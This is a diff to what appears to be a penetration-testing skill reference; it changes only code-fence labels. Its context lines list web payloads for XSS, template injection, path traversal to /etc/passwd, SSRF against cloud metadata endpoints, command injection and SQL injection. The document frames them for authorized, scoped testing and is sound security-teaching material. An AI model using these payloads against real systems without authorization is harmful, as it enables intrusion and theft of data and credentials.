@@ -96,7 +96,7 @@ CVE PoCs.
 
 **XSS — context-specific shape selection**:
 
-```
+```text
 HTML body context:           <svg onload=alert(1)>
 HTML attribute (unquoted):   x onmouseover=alert(1)
 HTML attribute (quoted):     ">x onmouseover=alert(1)
@@ -112,7 +112,7 @@ context is unknown on first probe.
 
 **SSTI — engine fingerprint and class test**:
 
-```
+```text
 Engine-fingerprint probes (which evaluator?):
   {{7*7}}      → Jinja2/Twig/Liquid → 49
   ${7*7}       → JSP/Spring SpEL/FreeMarker → 49
@@ -130,7 +130,7 @@ engine-version-specific and belong in a lab context, not in this skill.
 
 **LFI / Path Traversal — traversal shapes and wrappers**:
 
-```
+```text
 Basic traversal:             ../../../etc/passwd
 URL-encoded:                 %2e%2e%2f%2e%2e%2fetc%2fpasswd
 Double-encoded:              %252e%252e%252fetc%252fpasswd
@@ -144,7 +144,7 @@ Wrappers and encoding form depend on platform and filter stack; probe in lab.
 
 **SSRF — protocol and target shapes**:
 
-```
+```text
 Cloud-metadata targets (pattern level):
   AWS:    http://169.254.169.254/latest/meta-data/
   GCP:    http://metadata.google.internal/
@@ -165,7 +165,7 @@ production.
 
 **Command Injection — separator and bypass shapes**:
 
-```
+```text
 Common separators:  ; & | && ||
 Substitution:       $(cmd) `cmd` ${cmd}
 Newline:            \n cmd
@@ -180,7 +180,7 @@ For production PoC: a harmless probe (`id`, `hostname`, `whoami`), not `cat
 **SQL Injection — class fingerprint** (already broadly covered by SAST/DAST
 tooling, brief here):
 
-```
+```sql
 Tautology:          ' OR '1'='1
 Comment-based:      ' OR 1=1--
 Union-based test:   ' UNION SELECT NULL-- 
@@ -242,7 +242,7 @@ as fact without verification.
 
 Per probe or test:
 
-```
+```text
 Payload test — <class> in <context>
 RoE scope:        <confirmed>
 Context detect:   <HTML body | JS string | URL | ...>
